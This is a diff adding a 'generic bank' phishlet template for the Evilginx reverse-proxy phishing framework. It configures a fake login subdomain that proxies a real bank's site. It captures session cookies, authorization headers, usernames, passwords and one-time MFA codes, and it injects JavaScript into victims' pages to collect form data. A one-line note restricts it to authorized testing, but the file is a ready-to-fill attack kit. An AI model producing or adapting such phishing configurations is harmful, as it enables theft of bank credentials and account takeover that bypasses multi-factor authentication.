@@ -1,0 +1,93 @@
+# Generic Bank Phishlet Template
+# Use as a starting point for any bank target
+# Authorized penetration testing use only
+
+name: "generic-bank"
+author: "Red Team"
+min_evilginx_version: 3.0.0
+
+# Target bank domain configuration
+proxy_hosts:
+  - phish_subdomain: "login"           # Your subdomain (e.g., login.YOUR-DOMAIN.COM)
+    orig_subdomain: "online"           # Real bank's login subdomain
+    domain: "TARGET-BANK.com"          # Real bank domain (NO https://)
+    session_verification: true         # Verify session cookies work after capture
+    auto_filter: true                  # Auto-filter irrelevant requests
+
+# Sub-filters for path matching
+sub_filters:
+  - host: "login"
+    trg_url: ".*"                       # Match all URLs on this host
+    orig_url: ".*"                      # Proxy-matched paths to original domain
+
+# Authentication tokens to capture (session cookies, auth headers)
+auth_tokens:
+  - key: "JSESSIONID"                  # Java session cookie (common in banking)
+    type: "cookie"
+    description: "Java session identifier"
+  - key: "BANK_SESSION"                # Custom session cookie
+    type: "cookie"
+    description: "Bank session cookie"
+  - key: "rememberMe"                  # Persistent auth cookie
+    type: "cookie"
+    description: "Remember-me token"
+  - key: "X-CSRF-Token"               # Anti-CSRF token
+    type: "header"
+    description: "CSRF protection token"
+  - key: "Authorization"              # Bearer token / Basic auth
+    type: "header"
+    description: "Authorization header"
+
+# Credential capture targets
+credentials:
+  - type: "form"                       # HTML form field capture
+    selector: "input[name='username']" # CSS selector for username field
+    attribute: "value"                 # What to capture from the element
+    description: "Username / email"
+  - type: "form"
+    selector: "input[name='password']"
+    attribute: "value"
+    description: "Password"
+  - type: "form"
+    selector: "input[name='otp']"
+    attribute: "value"
+    description: "One-time passcode (MFA)"
+  - type: "form"
+    selector: "input[name='mfaCode']"
+    attribute: "value"
+    description: "MFA backup code"
+
+# JavaScript injection (runs in victim's browser)
+js_inject:
+  - trigger_delay: 0                   # Inject immediately on page load
+    trigger_selector: ""               # No specific trigger (inject on all)
+    script: |
+      // Capture form submissions silently
+      document.addEventListener('submit', function(e) {
+        var form = e.target;
+        var data = {};
+        for (var i = 0; i < form.elements.length; i++) {
+          var el = form.elements[i];
+          if (el.name && el.type !== 'submit') {
+            data[el.name] = el.value;
+          }
+        }
+        console.log('[Capture] Form data:', JSON.stringify(data));
+      });
+      
+      // Log page interactions for analysis
+      console.log('[Evilginx] Bank phishing page loaded successfully');
+
+# Login flow configuration
+login:
+  - host: "login"
+    path: "/login"                     # Login page path
+    submit_path: "/authenticate"       # Login form submission path
+    check_path: "/dashboard"           # Path to verify successful login
+
+# URLs that indicate successful authentication
+auth_urls:
+  - "/dashboard"
+  - "/account-summary"
+  - "/accounts"
+  - "/myaccounts"
